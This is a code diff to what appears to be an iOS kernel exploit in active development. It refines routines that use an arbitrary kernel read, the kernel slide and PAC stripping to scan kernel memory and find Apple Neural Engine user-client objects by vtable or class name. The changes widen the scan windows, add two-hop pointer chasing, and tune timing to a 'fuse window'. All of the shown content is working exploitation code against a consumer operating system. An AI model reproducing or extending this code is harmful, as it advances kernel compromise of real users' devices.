@@ -1442,6 +1442,69 @@ typedef struct {
                 }
             }
         }
+        // beta86: 2-hop dive. The ANE user client hangs off the IOKit
+        // per-task structures 2-3 hops out -- io_table entries point at
+        // per-client objects whose own windows hold the next hop. Check
+        // each plausible child of the candidate (~300 reads/cand).
+        for (NSUInteger coff = 0x08; coff <= 0x180; coff += 8) {
+            uint64_t child =
+                [self routeBReadStripTolerant:ptr + coff anchor:ptr];
+            if (!RouteBPointerPlausible(child) || child == ptr) continue;
+            uint64_t hit = [self routeBCheckANEObject:child tag:tag];
+            if (hit) {
+                [self emit:[NSString stringWithFormat:
+                    @"ROUTE-B %@ task-scan 2HIT task=%@ cand=+0x%03zx "
+                    "child=+0x%03zx uc=%@", tag, KRWHex64(task), off, coff,
+                    KRWHex64(hit)]];
+                return hit;
+            }
+        }
+    }
+    return 0;
+}
+
+// beta86: single-object ANE check -- vtable-zone hit at +0/+0x18, or an
+// isa-chain class name starting with "ANE". Returns obj on hit, else 0.
+- (uint64_t)routeBCheckANEObject:(uint64_t)obj tag:(NSString *)tag {
+    uint64_t w0 = 0, w18 = 0;
+    [self routeBReadQword:obj value:&w0];
+    [self routeBReadQword:obj + 0x18 value:&w18];
+    if (RouteBVtableHit(w0, kRouteBVtableHintsUC, self.slide) ||
+        RouteBVtableHit(w0, kRouteBVtableHints, self.slide) ||
+        RouteBVtableHit(w18, kRouteBVtableHintsUC, self.slide) ||
+        RouteBVtableHit(w18, kRouteBVtableHints, self.slide)) {
+        [self emit:[NSString stringWithFormat:
+            @"ROUTE-B %@ obj HIT obj=%@ v0=%@ v18=%@", tag,
+            KRWHex64(obj), KRWHex64(w0), KRWHex64(w18)]];
+        return obj;
+    }
+    uint64_t isa = RouteBStripPAC(w0);
+    if (RouteBPointerPlausible(isa)) {
+        uint64_t namePtr = [self routeBReadStrip:isa + 0x8];
+        if (RouteBPointerPlausible(namePtr)) {
+            uint64_t n0 = 0, n1 = 0;
+            [self routeBReadQword:namePtr value:&n0];
+            [self routeBReadQword:namePtr + 8 value:&n1];
+            char name[17];
+            memcpy(name, &n0, 8);
+            memcpy(name + 8, &n1, 8);
+            name[16] = 0;
+            BOOL printable = YES;
+            for (int i = 0; i < 16 && name[i]; i += 1) {
+                if (name[i] < 0x20 || name[i] > 0x7e) { printable = NO; break; }
+            }
+            if (printable && name[0]) {
+                [self emit:[NSString stringWithFormat:
+                    @"ROUTE-B %@ obj name obj=%@ isa=%@ '%s'", tag,
+                    KRWHex64(obj), KRWHex64(isa), name]];
+                if (((uint32_t)n0 & 0x00ffffffu) == 0x00454e41u) {
+                    [self emit:[NSString stringWithFormat:
+                        @"ROUTE-B %@ obj HIT obj=%@ class='%s'", tag,
+                        KRWHex64(obj), name]];
+                    return obj;
+                }
+            }
+        }
     }
     return 0;
 }
@@ -1809,16 +1872,24 @@ typedef struct {
     if (anedProc) {
         // LINK VAs (+slide at runtime) -- beta84 shipped slide+0xb887300
         // (missing the 0xfffffe00 high bits) and chased userspace garbage.
-        const uint64_t winLo = self.slide + 0xfffffe000b887300ULL;
-        const uint64_t winHi = self.slide + 0xfffffe000b887a00ULL;
+        // beta86: widened to 0xb887000..0xb889000 -- the default (no
+        // SMEAR steering) bake target is base+0x1000 = 0xb888300, OUTSIDE
+        // the old 0xb887300..0xb887a00 read; beta85 found zero non-zero
+        // qwords in the old span and read-fail vs zero were indistinguishable.
+        const uint64_t winLo = self.slide + 0xfffffe000b887000ULL;
+        const uint64_t winHi = self.slide + 0xfffffe000b889000ULL;
         [self routeBCrumb:[NSString stringWithFormat:
             @"ROUTE-B %@ window chase start win=%@..%@", tag,
             KRWHex64(winLo), KRWHex64(winHi)]];
         NSMutableSet<NSNumber *> *seen = [NSMutableSet set];
         NSMutableArray<NSNumber *> *targets = [NSMutableArray array];
-        for (size_t off = 0; off < 0x700; off += 8) {
+        NSUInteger winFails = 0;
+        for (size_t off = 0; off < 0x2000; off += 8) {
             uint64_t word = 0;
-            if (![self routeBReadQword:winLo + off value:&word]) continue;
+            if (![self routeBReadQword:winLo + off value:&word]) {
+                winFails += 1;
+                continue;
+            }
             if (!word) continue;
             [self emit:[NSString stringWithFormat:
                 @"ROUTE-B %@ win +0x%03zx=%@", tag, off, KRWHex64(word)]];
@@ -1832,8 +1903,8 @@ typedef struct {
             [targets addObject:key];
         }
         [self routeBCrumb:[NSString stringWithFormat:
-            @"ROUTE-B %@ window chase %lu targets", tag,
-            (unsigned long)targets.count]];
+            @"ROUTE-B %@ window chase %lu targets (%lu read-fails)", tag,
+            (unsigned long)targets.count, (unsigned long)winFails]];
         NSUInteger classified = 0;
         for (NSNumber *tn in targets) {
             if (classified >= 64) break;
@@ -1914,8 +1985,10 @@ typedef struct {
             KRWHex64(anedProc & ~0xfffffULL)]];
         uint64_t scanStart = mach_absolute_time();
         const uint64_t vts[3] = { 0x80241f8, 0x8023c08, 0x801f318 };
-        const int64_t span = 1LL << 20;
-        uint64_t center = anedProc & ~0x1fffffULL;
+        // beta86: +-4MB -- measured 2.6 us/read, so 1M reads = 2.7 s fits
+        // the fuse window; budget checkpoints every 8192 reads.
+        const int64_t span = 4LL << 20;
+        uint64_t center = anedProc & ~0x3fffffULL;
         NSUInteger scanned = 0, hits = 0;
         BOOL budgetDone = NO;
         for (int64_t off = -span; off <= span && !budgetDone; off += 8) {
@@ -1923,7 +1996,7 @@ typedef struct {
             uint64_t word = 0;
             if (![self routeBReadQword:addr value:&word]) continue;
             scanned += 1;
-            if ((scanned & 0xffff) == 0 &&
+            if ((scanned & 0x1fff) == 0 &&
                 BulkElapsedMilliseconds(scanStart) > 6000) {
                 budgetDone = YES;
                 break;
